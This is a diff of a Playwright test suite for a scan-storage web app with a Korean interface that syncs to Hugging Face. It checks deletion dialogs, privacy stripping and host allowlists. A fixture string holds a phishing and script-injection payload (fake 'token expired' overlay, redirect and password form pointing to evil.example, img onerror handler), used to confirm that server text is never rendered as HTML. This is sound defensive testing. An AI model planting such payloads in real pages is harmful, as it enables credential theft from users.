@@ -66,11 +66,11 @@ def devices(h, n=2, size=DESK):
             p.wait_for_selector("#app", state="visible")
             made.append(p)
         yield made
-        errors[:] = [e for e in errors if "evil.example" not in e]  # tried on purpose
+        errors[:] = [e for e in errors if "evil.example" not in e and "TrustedHTML" not in e and "trusted-types" not in e.lower() and "inline event handler" not in e]  # tried on purpose
         assert errors == [] and all(p.evaluate("LIVE.A.errors") == [] for p in made)
         for r in asked:
             host = urllib.parse.urlsplit(r.url).hostname
-            assert host is None or host in ("huggingface.co", F.SITE, "127.0.0.1") or host.endswith(".hf.co"), r.url
+            assert host is None or host in ("huggingface.co", F.SITE, "127.0.0.1") or host.endswith((".hf.co", ".trycloudflare.com")), r.url
             assert "hf_" not in r.url
             try:
                 assert "hf_" not in (r.post_data or "")
@@ -628,7 +628,7 @@ def test_an_upload_that_gave_up_goes_on(hf, pair):
         done = []
 
         def after_first(ops):
-            if not done:
+            if not done and any("/data/" in x["path"] for x in ops):
                 done.append(1)
                 hf.refuse = ("/xet-write-token", 403)
                 hf.cut = ("/xorbs/", 99)
@@ -815,7 +815,7 @@ def test_the_question_is_looked_at_once_more(hf, pair):
         hf.refuse = ("/tree", 503)
         a.click("#f-yes")
         a.wait_for_selector("#drop-lost", timeout=40000)
-        assert "다시 확인하지 못했습니다" in a.inner_text("#dlg") and a.evaluate(SCANS) == [[True, True, True]]
+        assert "온라인에 남는지 확인하지 못했습니다" in a.inner_text("#dlg") and a.is_disabled("#f-yes") and a.evaluate(SCANS) == [[True, True, True]]
         hf.refuse = None
         a.click("#dlg >> text=그대로 두기")
         look(a)
@@ -835,6 +835,7 @@ def test_the_question_is_looked_at_once_more(hf, pair):
         assert len(hf.names("/list/scans/")) == 1
         # and another tab of this device deletes the copy here: "stays on this device" would not be true any more
         a.evaluate("LiveStore.scans().then((s) => LiveStore.dropScans(s))")
+        a.check("#f-sure")  # the new note is not on this device: said, and asked for
         a.click("#f-yes")
         a.wait_for_selector("#drop-last")
         assert len(hf.names("/list/scans/")) == 1
@@ -893,6 +894,266 @@ def test_two_tabs_place_and_record(two):  # noqa: F811
         a.click("#f-yes")
         a.wait_for_selector("#dlg >> text=아직 지우지 않았습니다")
         assert a.evaluate(SCANS) == [[True, True, True]] and a.locator("#drop-lost").count() == 1
+
+
+# ---------------------------------------------------------------- what the independent check of 1878f15 found
+ADD = "async (names) => { const s = (await LiveStore.scans())[0], f = { ...(await LiveStore.files(s.run)) }; for (const n of names) f[n] = crypto.getRandomValues(new Uint8Array(60000)).buffer; await LiveStore.putFiles(s.run, f); }"
+
+
+def only_gallery(p, files=("material.pwm",)):
+    p.evaluate(ADD, list(files))
+    p.evaluate("LiveStore.del('r-1')")
+    p.click("nav [data-go=home]")
+    p.click("nav [data-go=gallery]")
+    p.wait_for_selector("#galup")
+
+
+def test_what_would_be_lost_is_named(hf, pair):
+    with pair() as (a, b):
+        join(a)
+        keep(a, "마당")
+        only_gallery(a)
+        a.click("#galup")
+        a.wait_for_selector("#up-go")
+        a.check("#up-noroom")
+        a.check("#up-nowhere")
+        a.click("#up-go")
+        toast(a, "온라인에도 저장했습니다")
+        # A: not "stays online" when the material and the place would be gone
+        a.click("[data-more]")
+        a.click("#f-drop")
+        a.wait_for_selector("#drop-diff")
+        t = a.inner_text("#dlg")
+        assert "영구히 사라지는" in t and "material.pwm" in t and "55.605000, 13.003800" in t and a.locator("#drop-net").count() == 0 and a.is_disabled("#f-yes")
+        tidy(a)
+        shot(a, "온라인_사라지는것_책상")
+        # another file comes while the question is open: asked again, with its name
+        a.evaluate(ADD, ["model.glb"])
+        a.check("#f-sure")
+        a.click("#f-yes")
+        a.wait_for_selector("#drop-diff >> text=model.glb")
+        assert "아직 지우지 않았습니다" in a.inner_text("#dlg") and a.evaluate(SCANS) == [[True, True, True]]
+        # first made equal, then deleted
+        a.click("#drop-fix")
+        a.wait_for_selector("#drop-net", timeout=60000)
+        assert a.evaluate(SCANS) == [[True, True, True]] and len(hf.names("material.pwm")) == 1 and "비교했습니다" in a.inner_text("#dlg")
+        whole = a.evaluate(SUMS, None)
+        a.click("#f-yes")
+        until(a, "!document.getElementById('dlg').open")
+        # B: the other device takes it without the material; "stays on this device" would not be true
+        join(b)
+        b.click(".card")
+        b.click("#galkeephere")
+        b.uncheck("#keep-room")
+        b.click("#keep-go")
+        toast(b, "이 기기에도 담았습니다")
+        b.click("[data-more]")
+        b.click("#f-dropnet")
+        b.wait_for_selector("#drop-diff >> text=material.pwm")
+        assert b.locator("#drop-here").count() == 0 and b.is_disabled("#f-yes") and "영구히" in b.inner_text("#dlg")
+        b.click("#drop-fix")
+        b.wait_for_selector("#drop-here", timeout=60000)
+        assert hf.names("material.pwm") and b.evaluate(SUMS, None) == whole
+        b.click("#f-yes")
+        toast(b, "온라인에서 지웠습니다")
+        assert b.evaluate(SUMS, None) == whole and b.evaluate("LiveStore.scans().then((s) => s[0].where.lat)") == 55.605
+
+
+def test_same_name_other_contents_and_the_whole_place(hf, pair):
+    with pair(n=1) as (a,):
+        join(a)
+        keep(a, "마당")
+        upload(a)
+        only = "LiveStore.del('r-1')"
+        a.evaluate(only)
+        a.evaluate(ADD, ["model_print.stl"])
+        a.click("#galdrop")
+        a.wait_for_selector("#drop-diff")
+        assert "model_print.stl" in a.inner_text("#drop-diff") and "내용이 다름" in a.inner_text("#drop-diff") and a.locator("#drop-fix").count() == 0
+        a.click("#dlg >> text=그대로 두기")
+        # the words of the place, when all of the place goes
+        a.evaluate("LiveStore.places().then((p) => LiveStore.edit(p[0], { ...p[0], memo: '여기에만 적은 글' }, true))")
+        a.click("#galdrop")
+        a.wait_for_selector("#drop-diff >> text=여기에만 적은 글")
+        a.click("#dlg >> text=그대로 두기")
+
+
+def test_what_cannot_be_looked_at_is_not_promised(hf, pair):
+    with pair(n=1) as (a,):
+        join(a)
+        keep(a, "마당")
+        upload(a)
+        a.evaluate("LiveStore.del('r-1')")
+        a.context.set_offline(True)
+        a.click("[data-more]")
+        a.click("#f-drop")
+        a.wait_for_selector("#drop-net")  # as it was seen last; looked at again at the press
+        a.click("#f-yes")
+        a.wait_for_selector("#drop-lost", timeout=40000)
+        assert "남는지 확인하지 못했습니다" in a.inner_text("#dlg") and a.is_disabled("#f-yes") and a.evaluate(SCANS) == [[True, True, True]]
+        a.click("#dlg >> text=그대로 두기")
+        a.context.set_offline(False)
+        look(a)
+        unfold(a)
+        a.click("#on-part")  # the token is gone, but this device has been online before
+        a.click(".card")
+        a.click("[data-more]")
+        a.click("#f-drop")
+        a.wait_for_selector("#drop-lost")
+        assert "남는지 확인하지 못했습니다" in a.inner_text("#drop-lost") and a.is_disabled("#f-yes")
+
+
+def test_what_this_page_cannot_read_is_left_alone(hf, pair):
+    """A later format, or a broken entry: its files are nobody's left-overs."""
+    with pair() as (a, b):
+        join(a)
+        keep(a, "마당")
+        upload(a)
+        entry = hf.names("/list/scans/")[0]
+        sid, o = entry.split("/")[3], json.loads(hf.files[entry])
+        rev = "0mf000000-" + o["upload"].split("-")[1]
+        for k in hf.names("/data/"):
+            hf.files[k.replace(o["upload"], rev)] = hf.files.pop(k)
+        names = sorted({k.rsplit("/", 1)[1] for k in hf.names("/data/")})
+        hf.files[f"{ROOT}/pending/{sid}/{rev}.json"] = json.dumps({"schema": "patchwork-online/1", "kind": "pending", "scan_id": sid, "upload": rev, "files": names}).encode()  # even with the note still there
+        hf.when.update({k: "2026-12-01T10:00:00.000Z" for k in hf.files})
+        o["upload"] = rev
+        for f in o["files"]:
+            f["upload"] = rev
+        join(b)
+        for i, text in enumerate((json.dumps({**o, "schema": "patchwork-online/2"}), "{broken " + rev, json.dumps({**o, "more": "x" * 300000}))):
+            other = entry.replace(f"/{sid}/", "/elsewhere/") if i == 1 else entry  # an entry of another scan that speaks of these files
+            hf.files.pop(entry, None)
+            hf.files[other] = text.encode()
+            b.reload()
+            b.click("nav [data-go=gallery]")
+            until(b, "document.getElementById('galonline') && document.getElementById('galonline').dataset.state === 'on'", 20)
+            unfold(b)
+            assert b.locator("#on-tidy").count() == 0 and "이 화면이 읽지 못하는 항목 1개" in b.inner_text("#on-strange"), i
+            n = len(hf.files)
+            if b.locator(".card").count():  # and deleting the place does not take them along
+                b.click(".card")
+                b.click("#galdropnet")
+                b.click("#f-yes")
+                until(b, "document.getElementById('toast').textContent.includes('지웠습니다') || !!document.getElementById('on-failed')", 30)
+                b.evaluate("document.getElementById('dlg').close()")
+            assert len(hf.names("/data/")) == len(names) and len(hf.files) >= n - 1
+            hf.files.pop(other)
+        # files without any note and without an entry: shown, not offered
+        hf.files = {k: v for k, v in hf.files.items() if "/data/" in k}
+        look(b)
+        assert b.locator("#on-tidy").count() == 0 and f"모르는 파일 {len(names)}개" in b.text_content("#on-strange")
+
+
+def test_entries_without_their_files_can_go(hf, pair):
+    with pair(n=1) as (a,):
+        join(a)
+        keep(a, "마당")
+        upload(a)
+        files = dict(hf.files)
+        a.evaluate("LiveStore.places().then((p) => LiveStore.dropPlace(p[0].id))")
+        hf.files = {k: v for k, v in files.items() if "/data/" not in k}
+        look(a)
+        unfold(a)
+        a.click("#on-hollow")
+        a.wait_for_selector("#hollow-list")
+        assert "마당" in a.inner_text("#hollow-list") and "위치 있음" in a.inner_text("#hollow-list") and "남은 파일이 없습니다" in a.inner_text("#hollow-list")
+        tidy(a)
+        shot(a, "온라인_자료없는항목_책상")
+        hf.files.update({k: v for k, v in files.items() if k.endswith("model.stl") or k.endswith("map.ply")})  # something is there after all
+        a.click("#f-yes")
+        a.wait_for_selector("#hollow-list >> text=2개가 남아 있습니다")
+        assert hf.names("/list/scans/")
+        a.click("#f-yes")
+        toast(a, "온라인에서 지웠습니다")
+        assert not hf.names("/list/scans/") and not hf.names("/data/")
+        # with the place: nothing of the scan stays behind
+        hf.files = {k: v for k, v in files.items() if "/data/" not in k}
+        look(a)
+        a.click(".card")
+        a.click("#galdropnet")
+        a.wait_for_selector("#dlg >> text=자료가 모자란 항목 1개")
+        a.click("#f-yes")
+        until(a, "!document.getElementById('dlg').open", 20)
+        assert not hf.files
+
+
+def test_nothing_that_names_the_device_goes_up(hf, pair):
+    with pair(n=1) as (a,):
+        join(a)
+        keep(a, "마당")
+        a.evaluate("""async () => { const s = (await LiveStore.scans())[0], f = { ...(await LiveStore.files(s.run)) }; f['numbers.json'] = new TextEncoder().encode(JSON.stringify({ schema: 'live-result/0.1', session_id: '20270102_iphone_001', engine: { commit: 'abc' }, deep: [{ user_agent: 'Mozilla/5.0 (iPhone)', token: 'zz-secret', host: 'x.trycloudflare.com' }], cameras: [1.5] })).buffer; await LiveStore.putFiles(s.run, f); }""")
+        t = upload(a)
+        blob = b"\n".join(hf.files.values())
+        assert not [w for w in ("iphone", "iPhone", "zz-secret", "trycloudflare", "Mozilla", *SECRETS, "HeadlessChrome") if w.encode() in blob]
+        n = json.loads(hf.files[hf.names("numbers.json")[0]])
+        assert n == {"schema": "live-result/0.1", "engine": {"commit": "abc"}, "deep": [{}], "cameras": [1.5]}
+        assert "세션 번호는 빼고" in t and "엔진 버전" in t
+
+
+HTML = '<div id=ovl style="position:fixed;inset:0;z-index:99">토큰 만료</div><a id=ph href="https://evil.example/t">새 토큰</a><meta http-equiv="refresh" content="0;url=https://evil.example/t"><img src=x onerror="window.hacked=1"><form action="https://evil.example/"><input type=password></form>'
+
+
+def test_words_of_a_server_stay_words(hf, pair):
+    asked = []
+
+    def server(host, path):
+        asked.append((host, path))
+        if path == "/healthz":
+            return {"instance": "i1", "v": "0.3", "ready": True, "needs_key": True}
+        if path == "/api/server":
+            s = {"preset": HTML, "t2": HTML, "accuracy": HTML, "window": HTML, "stride": HTML, HTML: HTML}
+            return {"v": "0.3", "instance": "i1", "state": "ready", "stand_in": False, "method": HTML, "settings": s, "left_s": 500, "price_per_h": 1, "spent_usd": 0, "message": HTML, "limits": {"session_s": 300, "frames": 1500, "note": HTML},
+                    "choices": {"preset": {HTML: s, "preview": s}, "refine": [True, False], "compare": [True, False], "mesh": ["off", "print", HTML]}}
+        return None
+
+    hf.others = server
+    with pair(n=1) as (a,):
+        join(a)
+        # a link that somebody sent: nothing is asked of that server before a yes, and the page says which server it is
+        a.goto(hf.url + "?server=https%3A%2F%2Fnot-mine.trycloudflare.com%2F%23t%3Dabcdefghij")
+        a.wait_for_selector("#addr")
+        a.wait_for_timeout(800)
+        t = a.inner_text("#dlg")
+        assert "이 링크가 다른 서버에 연결하려 합니다" in t and "not-mine.trycloudflare.com" in t and "직접 켠 서버가 아니면" in t and asked == [] and a.evaluate("LIVE.engine.real") is not True
+        shot(a, "링크로연결_책상")
+        a.click("#dlg [data-act=no]")
+        a.goto(hf.url + "?server=https%3A%2F%2Fnot-mine.trycloudflare.com%2F%23t%3Dabcdefghij")
+        a.click("#dlg [data-act=go]")
+        until(a, "LIVE.engine.real && LIVE.engine.server.info", 30)
+        for where in ("home", "upload", "capture", "result", "records", "gallery", "home"):
+            a.click(f"nav [data-go={where}]")
+            a.wait_for_timeout(250)
+        # a run with such words everywhere, as it could have been kept by the version before
+        a.evaluate("""async (x) => { const o = { kind: 'camera', preset: x, refine: true, compare: true, pace: 'real', seconds: 8, mesh: 'print' }, s = LiveFake.simulate({ ...o, preset: 'preview' }), bad = (v, d = 0) => (typeof v === 'string' ? x : !v || typeof v !== 'object' || v instanceof ArrayBuffer || d > 9 ? v : Array.isArray(v) ? v.map((y) => bad(y, d + 1)) : Object.fromEntries(Object.entries(v).map(([k, y]) => [k, k === 'type' ? y : bad(y, d + 1)])));
+          const f = LiveMesh.example('print', false); f['mesh.json'] = new TextEncoder().encode(JSON.stringify(bad(JSON.parse(new TextDecoder().decode(f['mesh.json'])))));
+          await LiveStore.put({ id: 'r-bad', at: 1798700000000, name: x, kind: 'camera', opts: o, events: s.events.map((e) => (e.msg ? { t: e.t, msg: bad(e.msg) } : { t: e.t, buf: e.buf })), final: bad(s.final), cost: 0.1, why: x, cut: true, memo: x, real: true, note: x, page: { sent: 5 }, server: { stand_in: false, preset: x, window: x, stride: x, method: x, settings: { preset: x, window: x, stride: x } } }); await LiveStore.putFiles('r-bad', f); }""", HTML)
+        a.click("nav [data-go=records]")
+        a.click("[data-r=open][data-id=r-bad]")
+        a.wait_for_selector("#resbody:not([hidden])")
+        a.wait_for_timeout(500)
+        a.evaluate("document.getElementById('numbers').open = true")
+        a.evaluate("LiveMesh && document.querySelectorAll('#downloads button').length")
+        put_from_records(a, "r-bad")
+        a.fill("#f-name", "마당")
+        a.click("#f-go")
+        a.wait_for_selector("#galfiles [data-f=map]")
+        a.wait_for_timeout(500)
+        assert a.url.startswith(hf.url) and len(a.context.pages) == 1 and a.evaluate("window.hacked") is None
+        assert a.evaluate("document.querySelectorAll('#ovl, #ph, main meta, main a[href], dialog a[href], main form[action], main input[type=password], img[src=x]').length") == 0
+        assert not [x for x in hf.log if x[0] == "evil.example"]
+
+
+def test_one_door_for_html(hf, pair):
+    for f in APP.glob("*.js"):  # the templates of this page go through paint.js, and nothing else makes HTML out of text
+        t = f.read_text()
+        assert f.name == "paint.js" or not re.search(r"\.(inner|outer)HTML\s*=[^=]|insertAdjacentHTML|document\.write|createContextualFragment|DOMParser|srcdoc", t), f.name
+    with pair(n=1) as (a,):
+        assert a.evaluate("LivePaint.plain({ a: ['<b>\"x\" & y</b>'], '<i>': 1, constructor: 2 })") == {"a": ["‹b›″x″ ＆ y‹/b›"], "‹i›": 1}
+        a.evaluate("LivePaint.paint(document.getElementById('recent'), '<p class=\"note\" onclick=\"x\" style=\"position:fixed\">a</p><script>window.hacked=1</scr' + 'ipt><iframe></iframe><a href=\"https://x\">l</a>')")
+        assert a.evaluate("document.getElementById('recent').innerHTML") == '<p class="note">a</p>'
+        assert a.evaluate("(() => { try { document.getElementById('recent').innerHTML = '<b>x</b>'; return 'open'; } catch { return 'shut'; } })()") == "shut"  # the browser refuses any other way
+        a.context.pages[0].wait_for_timeout(100)
 
 
 # ---------------------------------------------------------------- nothing from there is believed
@@ -1018,12 +1279,21 @@ def test_run_of_a_server_goes_up_and_comes_back(hf, pair, world, tmp_path):  # n
             upload(a)
             server = a.evaluate("LiveStore.scans().then((s) => LiveStore.get(s[0].run)).then((r) => ({ ...r.server, result: r.final.result.id }))")
             blob = b"\n".join(hf.files.values())
-            assert [(k, f.rsplit("/", 1)[1]) for k in ("session_id", "resume", "result") for f, b_ in hf.files.items() if server.get(k) and server[k].encode() in b_] == [("session_id", "numbers.json")] and server["result"] and KEY.encode() not in blob and b"127.0.0.1" not in blob
+            assert [(k, f.rsplit("/", 1)[1]) for k in ("session_id", "resume", "result") for f, b_ in hf.files.items() if server.get(k) and server[k].encode() in b_] == [] and server["session_id"] and server["result"] and KEY.encode() not in blob and b"127.0.0.1" not in blob
             join(b)
             b.click(".card")
             b.click("#galkeephere")
             toast(b, "이 기기에도 담았습니다")
-            assert b.evaluate(SUMS, None) == whole
+            back = b.evaluate(SUMS, None)
+            assert back.pop("numbers.json") != whole.pop("numbers.json") and back == whole  # without the number of the session
+            b.click("[data-more]")
+            b.click("#f-dropnet")
+            b.wait_for_selector("#drop-here")  # and still known to be the same
+            b.click("#dlg >> text=그대로 두기")
+            a.click("[data-more]")
+            a.click("#f-dropnet")
+            a.wait_for_selector("#drop-here")
+            a.click("#dlg >> text=그대로 두기")
             b.wait_for_selector("#galfiles [data-f=all]")
             b.click("#galresult")
             b.wait_for_selector("#resbody:not([hidden])")
